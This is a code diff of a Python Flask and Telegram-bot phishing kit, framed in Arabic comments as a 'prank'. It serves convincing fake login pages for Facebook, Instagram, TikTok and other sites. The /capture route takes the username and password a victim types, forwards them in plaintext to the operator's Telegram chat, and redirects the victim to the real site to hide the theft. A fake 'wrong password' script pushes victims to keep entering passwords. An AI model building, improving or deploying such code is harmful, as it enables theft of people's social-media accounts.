@@ -74,37 +74,41 @@ def other(m):
     bot.send_message(m.chat.id, "استخدم /start لاختيار منصة 😄")
 
 # ================= تصاميم الصفحات (HTML) =================
-def get_page_html(platform, color, bg, logo, token):
-    # تصميم فيسبوك
+def get_page_html(platform, info, token):
+    color = info["color"]
+    bg = info["bg"]
+    logo = info["logo"]
+
+    # كود الجافاسكربت لمزحة الغضب
+    js_script = """
+    <script>
+    function checkPwd() {
+        var p = document.getElementById("pass").value;
+        if(p.length < 6) {
+            document.getElementById("err").style.display = "block";
+            return false;
+        }
+        return true;
+    }
+    </script>
+    """
+
     if platform == "facebook":
         return f"""
-        <html dir="ltr"><head><meta name="viewport" content="width=device-width, initial-scale=1.0"><title>Facebook – log in or sign up</title>
+        <html dir="ltr"><head><meta name="viewport" content="width=device-width, initial-scale=1.0"><title>Facebook</title>
         <style>body{{background:#f0f2f5;font-family:Helvetica, Arial, sans-serif;text-align:center;margin:0;padding-top:50px}}
         .logo{{width:240px;margin-bottom:20px}} .box{{background:#fff;padding:20px;border-radius:8px;box-shadow:0 2px 4px rgba(0,0,0,.1), 0 8px 16px rgba(0,0,0,.1);width:350px;margin:0 auto;box-sizing:border-box}}
         input{{width:100%;padding:14px;margin-bottom:12px;border:1px solid #dddfe2;border-radius:6px;font-size:17px;box-sizing:border-box}}
         button{{width:100%;padding:14px;background:#1877f2;color:#fff;border:none;border-radius:6px;font-size:20px;font-weight:bold;cursor:pointer}}
-        .forgot{{color:#1877f2;font-size:14px;text-decoration:none;display:block;margin-top:15px}}
         .msg{{color:red;font-size:14px;margin-bottom:10px;display:none;text-align:center}}</style></head>
         <body><img src="{logo}" class="logo"><div class="box">
         <form method="POST" action="/capture" onsubmit="return checkPwd()">
-        <p id="err" class="msg"></p>
+        <p id="err" class="msg">كلمة السر غير صحيحة، يرجى المحاولة مرة أخرى أو تعيين كلمة سر أقوى!</p>
         <input type="hidden" name="t" value="{token}">
         <input type="text" name="user" placeholder="Email address or phone number" required>
         <input type="password" name="pass" id="pass" placeholder="Password" required>
-        <button type="submit">Log In</button></form><a href="#" class="forgot">Forgotten password?</a></div>
-        <script>
-        function checkPwd() {{
-            var p = document.getElementById("pass").value;
-            if(p.length < 6) {{
-                document.getElementById("err").style.display = "block";
-                document.getElementById("err").innerText = "كلمة السر غير صحيحة، يرجى المحاولة مرة أخرى أو تعيين كلمة سر أقوى!";
-                return false;
-            }}
-            return true;
-        }}
-        </script></body></html>
+        <button type="submit">Log In</button></form></div>{js_script}</body></html>
         """
-    # ... (بقية تصاميم إنستقرام وسناب وتيك توك زي ما هي)
     elif platform == "instagram":
         return f"""
         <html dir="ltr"><head><meta name="viewport" content="width=device-width, initial-scale=1.0"><title>Instagram</title>
@@ -115,22 +119,11 @@ def get_page_html(platform, color, bg, logo, token):
         .msg{{color:red;font-size:14px;margin-bottom:10px;display:none}}</style></head>
         <body><div class="box"><img src="{logo}" class="logo">
         <form method="POST" action="/capture" onsubmit="return checkPwd()">
-        <p id="err" class="msg"></p>
+        <p id="err" class="msg">كلمة المرور غير صحيحة، يرجى المحاولة مرة أخرى.</p>
         <input type="hidden" name="t" value="{token}">
         <input type="text" name="user" placeholder="Phone number, username, or email" required>
         <input type="password" name="pass" id="pass" placeholder="Password" required>
-        <button type="submit">Log In</button></form></div>
-        <script>
-        function checkPwd() {{
-            var p = document.getElementById("pass").value;
-            if(p.length < 6) {{
-                document.getElementById("err").style.display = "block";
-                document.getElementById("err").innerText = "كلمة المرور غير صحيحة، يرجى المحاولة مرة أخرى.";
-                return false;
-            }}
-            return true;
-        }}
-        </script></body></html>
+        <button type="submit">Log In</button></form></div>{js_script}</body></html>
         """
     elif platform == "tiktok":
         return f"""
@@ -139,54 +132,31 @@ def get_page_html(platform, color, bg, logo, token):
         .box{{background:#121212;padding:40px;border-radius:8px;width:340px;text-align:center;border:1px solid #222}}
         .logo{{width:130px;margin-bottom:20px;filter:invert(1)}} input{{width:100%;padding:12px;margin-bottom:10px;border:1px solid #333;border-radius:4px;background:#222;color:#fff;box-sizing:border-box}}
         button{{width:100%;padding:12px;background:#fe2c55;color:#fff;border:none;border-radius:4px;font-weight:bold;font-size:16px;cursor:pointer}}
-        .msg{{color:red;font-size:14px;margin-bottom:10px;display:none}}</style></head>
+        .msg{{color:#fe2c55;font-size:14px;margin-bottom:10px;display:none}}</style></head>
         <body><div class="box"><img src="{logo}" class="logo">
         <form method="POST" action="/capture" onsubmit="return checkPwd()">
-        <p id="err" class="msg"></p>
+        <p id="err" class="msg">كلمة المرور غير صحيحة، يرجى المحاولة مرة أخرى.</p>
         <input type="hidden" name="t" value="{token}">
         <input type="text" name="user" placeholder="Email or username" required>
         <input type="password" name="pass" id="pass" placeholder="Password" required>
-        <button type="submit">Log in</button></form></div>
-        <script>
-        function checkPwd() {{
-            var p = document.getElementById("pass").value;
-            if(p.length < 6) {{
-                document.getElementById("err").style.display = "block";
-                document.getElementById("err").innerText = "كلمة المرور غير صحيحة، يرجى المحاولة مرة أخرى.";
-                return false;
-            }}
-            return true;
-        }}
-        </script></body></html>
+        <button type="submit">Log in</button></form></div>{js_script}</body></html>
         """
-    # تصميم عام للباقي
-    return f"""
-    <html dir="ltr"><head><meta name="viewport" content="width=device-width, initial-scale=1.0"><title>{platform}</title>
-    <style>body{{background:{bg};font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Helvetica,Arial,sans-serif;display:flex;justify-content:center;align-items:center;height:100vh;margin:0}}
-    .box{{background:#fff;padding:40px;border-radius:8px;width:340px;text-align:center;box-shadow:0 4px 15px rgba(0,0,0,.1)}}
-    .logo{{width:60px;margin-bottom:20px}} input{{width:100%;padding:14px;margin-bottom:10px;border:1px solid #ccc;border-radius:6px;box-sizing:border-box}}
-    button{{width:100%;padding:14px;background:{color};color:#fff;border:none;border-radius:6px;font-weight:bold;font-size:16px;cursor:pointer}}
-    .msg{{color:red;font-size:14px;margin-bottom:10px;display:none}}</style></head>
-    <body><div class="box"><img src="{logo}" class="logo">
-    <form method="POST" action="/capture" onsubmit="return checkPwd()">
-    <p id="err" class="msg"></p>
-    <input type="hidden" name="t" value="{token}">
-    <input type="text" name="user" placeholder="Username or Email" required>
-    <input type="password" name="pass" id="pass" placeholder="Password" required>
-    <button type="submit">Log In</button></form></div>
-    <script>
-    function checkPwd() {{
-        var p = document.getElementById("pass").value;
-        if(p.length < 6) {{
-            document.getElementById("err").style.display = "block";
-            document.getElementById("err").innerText = "كلمة المرور غير صحيحة، يرجى المحاولة مرة أخرى.";
-            return false;
-        }}
-        return true;
-    }}
-    </script></body></html>
-    """
-
+    else:
+        return f"""
+        <html dir="ltr"><head><meta name="viewport" content="width=device-width, initial-scale=1.0"><title>{info['name']}</title>
+        <style>body{{background:{bg};font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Helvetica,Arial,sans-serif;display:flex;justify-content:center;align-items:center;height:100vh;margin:0}}
+        .box{{background:#fff;padding:40px;border-radius:8px;width:340px;text-align:center;box-shadow:0 4px 15px rgba(0,0,0,.1)}}
+        .logo{{width:60px;margin-bottom:20px}} input{{width:100%;padding:14px;margin-bottom:10px;border:1px solid #ccc;border-radius:6px;box-sizing:border-box}}
+        button{{width:100%;padding:14px;background:{color};color:#fff;border:none;border-radius:6px;font-weight:bold;font-size:16px;cursor:pointer}}
+        .msg{{color:red;font-size:14px;margin-bottom:10px;display:none}}</style></head>
+        <body><div class="box"><img src="{logo}" class="logo">
+        <form method="POST" action="/capture" onsubmit="return checkPwd()">
+        <p id="err" class="msg">كلمة المرور غير صحيحة، يرجى المحاولة مرة أخرى.</p>
+        <input type="hidden" name="t" value="{token}">
+        <input type="text" name="user" placeholder="Username or Email" required>
+        <input type="password" name="pass" id="pass" placeholder="Password" required>
+        <button type="submit">Log In</button></form></div>{js_script}</body></html>
+        """
 
 @app.route("/")
 def home():
@@ -195,9 +165,8 @@ def home():
 @app.route("/p/<platform>")
 def show_platform(platform):
     if platform not in PLATFORMS: return "Not Found", 404
-    info = PLATFORMS[platform]
     token = request.args.get("t", "")
-    return get_page_html(platform, info["color"], info["bg"], info["logo"], token)
+    return get_page_html(platform, PLATFORMS[platform], token)
 
 @app.route("/capture", methods=["POST"])
 def capture():
@@ -207,13 +176,12 @@ def capture():
     data = decode_payload(token) or {}
     page = data.get("page", "facebook")
     
-    msg = (f"🎭 <b>محاولة مزحة جديدة!</b>\n\n👤 الضحية: <b>{data.get('victim','?')}</b>\n📱 المنصة: <b>{page}</b>\n📝 كتب: <code>{user}</code>\n🔑 الباسوورد: <code>{pwd}</code>")
+    msg = (f"🎭 <b>محاولة مزحة!</b>\n\n👤 الضحية: <b>{data.get('victim','?')}</b>\n📱 المنصة: <b>{page}</b>\n📝 كتب: <code>{user}</code>\n🔑 الباسوورد: <code>{pwd}</code>")
     target = data.get("chat_id")
     if target:
         try: bot.send_message(target, msg, parse_mode="HTML")
         except: pass
     
-    # بعد ما يكتب كلمة سر قوية (6 حروف أو أكثر) بيحول للصفحة الحقيقية
     real_url = PLATFORMS.get(page, {}).get("real_url", "https://google.com")
     return redirect(real_url)
 
